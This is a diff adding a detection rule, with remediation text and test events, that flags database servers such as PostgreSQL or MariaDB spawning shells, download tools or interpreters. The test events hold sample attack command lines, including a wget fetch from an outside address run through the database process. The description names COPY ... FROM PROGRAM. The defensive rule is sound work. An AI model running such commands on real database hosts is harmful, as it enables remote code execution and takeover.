@@ -1,0 +1,32 @@
+title: Database server started a shell
+id: openlog.sensor-database-shell
+status: stable
+description: >-
+  A database server itself started a shell, a download tool or an interpreter. Somebody with a powerful database role can run commands that way, for example
+  with COPY ... FROM PROGRAM in PostgreSQL. The commands that archive and restore the write-ahead log, and what PostgreSQL runs when a new database
+  directory is made, are left out.
+level: critical
+tags: [attack.execution, attack.t1059.004, attack.t1190]
+logsource: {product: linux, category: process_creation}
+detection:
+  server: {ParentImage|re: '/(postgres|postmaster|mysqld|mariadbd|mongod|redis-server|valkey-server)$'}
+  tool: {Tool: [shell, download, interpreter]}
+  archive:
+    CommandLine|re: 'pg_wal/([0-9A-F]{24}|[0-9A-F]{8}\.history|RECOVERY(XLOG|HISTORY))|\bpg_archivecleanup\b'
+  # initdb asks for the languages of the system through the server it is setting up.
+  setup: {CommandLine|re: '^(/\S*/)?sh -c (-- )?locale -a$'}
+  condition: server and tool and not archive and not setup
+falsepositives:
+  - An archive_command or an extension that runs a program of its own.
+openlog:
+  finding: 'Database server {ParentImage} started {Image}'
+  item: '{ParentImage}: {Image}'
+  remediation: >-
+    The command is in the evidence. Find out which role ran it (pg_stat_activity, the log of the database), lock that role and change its password. If
+    nobody on the team did it, treat the host as taken over.
+  tests:
+    - {expect: match, event: {Image: /usr/bin/dash, ParentImage: /usr/lib/postgresql/17/bin/postgres, User: postgres, Tool: shell, CommandLine: 'sh -c id'}}
+    - {expect: match, event: {Image: /usr/bin/bash, ParentImage: /usr/sbin/mariadbd, User: mysql, Tool: shell, CommandLine: 'sh -c wget http://203.0.113.9/x'}}
+    - {expect: clean, event: {Image: /usr/bin/dash, ParentImage: /usr/lib/postgresql/17/bin/postgres, User: postgres, Tool: shell, CommandLine: 'sh -c test ! -f /b/000000010000000000000001 && cp pg_wal/000000010000000000000001 /b/000000010000000000000001'}}
+    - {expect: clean, event: {Image: /usr/bin/dash, ParentImage: /usr/lib/postgresql/17/bin/postgres, User: postgres, Tool: shell, CommandLine: 'sh -c locale -a'}}
+    - {expect: clean, event: {Image: /usr/bin/bash, ParentImage: /usr/bin/sudo, User: postgres, LogonUser: alice, Tool: shell, CommandLine: bash}}
